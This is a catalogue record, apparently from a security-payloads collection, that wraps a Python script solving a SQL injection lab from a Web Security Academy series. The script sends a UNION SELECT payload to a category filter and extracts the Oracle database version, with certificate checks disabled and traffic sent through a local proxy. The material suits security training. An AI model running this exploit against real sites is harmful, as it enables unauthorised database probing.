@@ -1,0 +1,63 @@
+id: wsa/sql-injection/lab-07/sqli_lab_07.py
+title: sqli_lab_07.py
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-07/sqli_lab_07.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-07/sqli_lab_07.py
+source_license: GPL-3.0-or-later
+upstream_hash: bbf0bb5a1a7723e8ba4b93ccfffb42d539dda7e3522941678b3fd646e53b0c31
+ingest_hash: 11edc9ef710a43b57f8b5ca9c720094817248cb8e68fb7d0e0af635b96cb2263
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # sqli_lab_07.py
+
+  ```python
+  #!/usr/bin/env python3
+
+  import requests
+  import sys
+  import urllib3
+  from bs4 import BeautifulSoup
+  import re
+
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}
+
+  def exploit_sqli_version(url):
+      path = "/filter?category=Gifts"
+      sql_payload = "' UNION SELECT banner, NULL from v$version--"
+      r = requests.get(url + path + sql_payload, verify=False, proxies=proxies)
+      res = r.text
+      if "Oracle Database" in res:
+          print("[+] Found the database version.")
+          soup = BeautifulSoup(res,'html.parser')
+          version = soup.find(text=re.compile('.*Oracle\sDatabase.*'))
+          print("[+] The Oracle database version is: " + version)
+          return True
+      return False
+
+  def main():
+      try:
+          url = sys.argv[1].strip()
+      except IndexError:
+          print("[-] Usage: %s <url>" % sys.argv[0])
+          print("[-] Example: %s www.example.com" % sys.argv[0])
+          sys.exit(-1)
+
+      print("[+] Dumping the version of the database...")
+      if not exploit_sqli_version(url):
+          print("[-] Unable to dump the database version.")
+
+
+  if __name__ == "__main__":
+     main()
+  ```
